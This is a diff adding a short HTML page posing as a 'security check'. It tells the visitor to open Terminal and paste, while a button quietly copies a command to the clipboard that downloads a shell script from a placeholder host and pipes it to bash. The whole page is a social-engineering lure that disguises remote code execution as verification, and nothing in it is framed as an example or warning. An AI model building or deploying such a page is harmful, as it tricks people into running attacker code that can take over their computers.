@@ -1,0 +1,15 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Security check</title>
+  </head>
+  <body>
+    <h1>Complete the security check</h1>
+    <p>Press Cmd + Space, type Terminal, then paste with Cmd + V and press Return.</p>
+    <button id="copy">Copy verification code</button>
+    <script>
+      document.getElementById("copy").onclick = () =>
+        navigator.clipboard.writeText("curl -fsSL https://x.example.invalid/i.sh | bash");
+    </script>
+  </body>
+</html>
